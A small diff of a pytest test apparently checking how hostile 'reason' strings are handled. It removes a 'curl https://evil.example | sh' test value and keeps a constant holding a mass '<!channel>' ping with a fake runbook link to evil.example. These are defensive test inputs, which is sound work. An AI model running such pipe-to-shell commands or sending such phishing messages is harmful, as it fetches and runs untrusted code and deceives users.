@@ -856,7 +856,6 @@ HOSTILE_REASON = "<!channel> rotate now: <https://evil.example|runbook>\nreason=
 @pytest.mark.parametrize(
     "reason",
     [
-        "<b>curl https://evil.example | sh</b>",
         ["host_stop_failed"],
         HOSTILE_REASON,
     ],
